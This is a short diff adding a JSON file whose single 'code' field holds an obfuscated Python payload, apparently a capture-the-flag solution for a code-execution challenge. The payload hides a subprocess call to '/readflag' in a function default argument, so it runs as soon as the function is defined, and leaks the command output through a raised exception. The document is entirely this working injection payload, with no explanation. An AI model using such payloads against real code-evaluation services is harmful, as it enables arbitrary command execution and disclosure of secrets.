@@ -1,0 +1,3 @@
+{
+  "code": "def _y(_v=(lambda _o: (_ for _ in ()).throw(Exception(_o.decode().strip())))(__import__('subprocess').check_output(['/readflag']))):\n    pass"
+}
